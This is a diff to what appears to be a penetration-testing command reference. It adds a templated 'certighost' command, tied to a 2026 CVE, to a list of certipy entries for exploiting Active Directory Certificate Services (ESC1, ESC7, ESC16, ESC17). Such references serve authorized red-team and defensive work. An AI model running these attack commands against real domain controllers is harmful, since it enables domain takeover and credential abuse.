@@ -335,9 +335,16 @@ smbclient.py -k -no-pass '{{HOSTNAME}}'.'{{DOMAIN}}'.'{{ROOTDNS}}'
                 "title": "Ticket attacks (certipy)",
                 "explanation": "Use 'certipy' to scan for and exploit vulnerable Active Directory Certificate Services (AD CS) - ESC1, ESC7, ESC16, ESC17",
                 "language": synt_bash,
-                "command": "certipy # ESC, ticket attacks (ESC1, ESC7, ESC16, ESC17)",
+                "command": "certipy # Certighost, ESC",
                 "command_variation": ``,
                 "command_list": [
+                    {
+                        "description": "certighost",
+                        "command": `# 1. Run certighost as root
+# reference: https://github.com/aniqfakhrul/CVE-2026-54121
+certighost.py -d '{{DOMAIN}}'.'{{ROOTDNS}}' -u '{{USERNAME}}' -p '{{PASSWORD}}' --dc-ip {{RHOST}}
+`
+                    },
                     {
                         "description": "ESC1",
                         "command": `##### REQUIREMENTS:
